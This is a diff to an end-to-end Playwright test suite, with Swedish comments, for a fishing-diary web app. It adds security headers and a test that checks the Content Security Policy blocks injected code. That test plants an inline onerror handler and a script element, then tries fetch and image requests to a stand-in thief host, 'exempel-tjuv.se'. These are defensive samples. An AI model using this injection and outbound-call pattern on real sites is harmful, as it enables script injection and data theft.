@@ -5,6 +5,7 @@ const http = require('http'), fs = require('fs'), path = require('path'), os = r
 const { chromium } = require('playwright');
 const { setup, createDrive, PNG, wxOpts } = require('./mock');
 const { fixtures } = require('./fixtures');
+const { ALL: HEADERS } = require('../tools/headers');   // samma skydd (CSP) som på metedagboken.se
 
 // MDB_ROOT=dist kör testerna mot det byggda (minifierade) i stället för källkoden
 const ROOT = process.env.MDB_ROOT ? path.resolve(__dirname, '..', process.env.MDB_ROOT) : path.join(__dirname, '..');
@@ -88,7 +89,7 @@ function serve() {
     const srv = http.createServer((q, r) => {
       let p = decodeURIComponent(new URL(q.url, 'http://x').pathname); if (p.endsWith('/')) p += 'index.html';
       const f = path.join(ROOT, p); if (!f.startsWith(ROOT) || !fs.existsSync(f)) { r.writeHead(404); return r.end(); }
-      r.writeHead(200, { 'Content-Type': TYPES[path.extname(f)] || 'application/octet-stream' }); fs.createReadStream(f).pipe(r);
+      r.writeHead(200, { ...HEADERS, 'Content-Type': TYPES[path.extname(f)] || 'application/octet-stream' }); fs.createReadStream(f).pipe(r);
     }).listen(0, 'localhost', () => res(srv));
   });
 }
@@ -96,7 +97,8 @@ function serve() {
 async function newApp(browser, base, drive, opts = {}) {
   const ctx = await browser.newContext({ viewport: opts.viewport || { width: 1200, height: 850 }, colorScheme: 'dark', ...(opts.ctx || {}) });
   await setup(ctx, drive || createDrive(), { welcome: opts.welcome });
-  const page = await ctx.newPage(); page.errors = []; if (process.env.DBG) page.on('console', m => console.log('KONSOL', m.text()));
+  const page = await ctx.newPage(); page.errors = [];
+  ctx.on('console', m => { if (/Content Security Policy/.test(m.text())) { page.errors.push('CSP: ' + m.text().slice(0, 300)); console.log('  CSP', m.text().slice(0, 300)); } }); if (process.env.DBG) page.on('console', m => console.log('KONSOL', m.text()));
   page.on('pageerror', e => page.errors.push(e.message + (process.env.DBG ? ' @ ' + (e.stack || '').split('\n').slice(0, 3).join(' | ') : '')));
   if (opts.google !== false) await page.addInitScript(() => localStorage.setItem('fd_cid', 'test.apps.googleusercontent.com'));
   await page.goto(base + '/index.html'); await page.waitForTimeout(400);
@@ -696,6 +698,21 @@ const scenarios = {
     await page.evaluate(() => { closeSheets(); openPos({ pos: null }, { water: swims[0].water }, () => {}, {}); }); await W(600); await tips('välj plats');
     check('inga sidfel', !page.errors.length, page.errors); await ctx.close();
   },
+  async 'Skyddet i webbläsaren (CSP)'(b, base) {
+    const h = (await fetch(base + '/index.html')).headers;
+    check('får inte bäddas in', /frame-ancestors 'none'/.test(h.get('content-security-policy')) && h.get('x-frame-options') === 'DENY');
+    const { ctx, page } = await newApp(b, base); let out = 0;
+    await ctx.route(/exempel-tjuv\.se/, r => { out++; r.fulfill({ status: 200, headers: { 'access-control-allow-origin': '*' }, body: '' }); });
+    const r = await page.evaluate(async () => {
+      const d = document.createElement('div'); d.innerHTML = '<img src="data:," onerror="window.__kord=1">'; document.body.append(d);
+      const s = document.createElement('script'); s.textContent = 'window.__kord=2'; document.body.append(s);
+      const f = await fetch('https://exempel-tjuv.se/').then(() => 'skickat', () => 'stoppat');
+      new Image().src = 'https://exempel-tjuv.se/x.png'; await new Promise(r => setTimeout(r, 400));
+      return { kord: window.__kord || 0, f }; });
+    check('inskjuten kod körs inte', r.kord === 0, r);
+    check('inget skickas till okända adresser', r.f === 'stoppat' && out === 0, [r, out]);
+    await ctx.close();
+  },
   async 'Full lagring ger besked och inget hänger sig'(b, base) {
     const drive = createDrive(), { ctx, page } = await newApp(b, base, drive, { import: false });
     // När utrymmet är slut avbryts transaktionen med abort (inget error). Efterliknas genom att avbryta varje skrivning.
@@ -896,7 +913,7 @@ const scenarios = {
       if (/\/index\.html$/.test(p)) { r.writeHead(307, { Location: './' }); return r.end(); } if (p === '/integritet.html') { r.writeHead(307, { Location: '/integritet' }); return r.end(); }
       if (p.endsWith('/')) p += 'index.html'; if (p === '/integritet') p += '.html';
       const f = path.join(ROOT, p); if (!f.startsWith(ROOT) || !fs.existsSync(f)) { r.writeHead(404); return r.end(); }
-      r.writeHead(200, { 'Content-Type': TYPES[path.extname(f)] || 'application/octet-stream' }); fs.createReadStream(f).pipe(r);
+      r.writeHead(200, { ...HEADERS, 'Content-Type': TYPES[path.extname(f)] || 'application/octet-stream' }); fs.createReadStream(f).pipe(r);
     });
     await new Promise(res => srv.listen(0, 'localhost', res)); const base = 'http://localhost:' + srv.address().port;
     const { ctx, page } = await newApp(b, base);
@@ -1162,6 +1179,7 @@ const scenarios = {
     await page.click('#list .card'); await W(300); await page.click('#vEdit'); await W(300);
     check('tom dag markeras i redigeringen', await page.$$eval('select[data-k=cdate].miss', l => l.length) > 0);
     for (const sel of await page.$$('select[data-k=cdate].miss')) await sel.selectOption({ index: 1 });
+    check('markeringen försvinner när dagen är vald', !(await page.$('select[data-k=cdate].miss')));
     await page.click('#eSave'); await W(900);
     if (await page.$('#viewSheet:not([hidden])')) { await page.goBack(); await W(400); }
     const n1 = await page.$$eval('#list .card', l => l.length);
@@ -1916,6 +1934,12 @@ const scenarios = {
     await tab(page, 'pass'); await page.click('#list .card:has-text("2020")'); await page.click('#vEdit'); await W(300);
     const s2 = await page.$$eval('.catchrow .cph .side', l => l.map(e => e.textContent));
     check('sparat på fångsten', JSON.stringify(s2) === '["Vänster","Höger","Sida?"]', s2);
+    // Live-läget: svaret skulle inte användas, så bilden ska inte skickas (användaren betalar för varje anrop)
+    await page.reload(); await W(500); const before = calls.length;
+    await page.click('#liveBtn'); await W(200); await page.fill('#lsWater', 'Kyrkviken'); await page.fill('#lsTarget', 'Karp'); await page.click('#lsGo'); await W(400);
+    await page.click('[data-ev=fish]'); await W(200); await page.setInputFiles('#lfPh', { name: 'l.png', mimeType: 'image/png', buffer: PNG }); await W(1500);
+    const live = (await idbAll(page, 'passes')).find(x => x.live);
+    check('live-läget skickar inget till AI', calls.length === before && !!(live?.catches[0]?.photo || live?.catches[0]?.photos?.length), [calls.length - before, live?.catches]);
     check('inga sidfel', !page.errors.length, page.errors); await ctx.close();
   },
   async 'Byt namn på och slå ihop vatten'(b, base) {
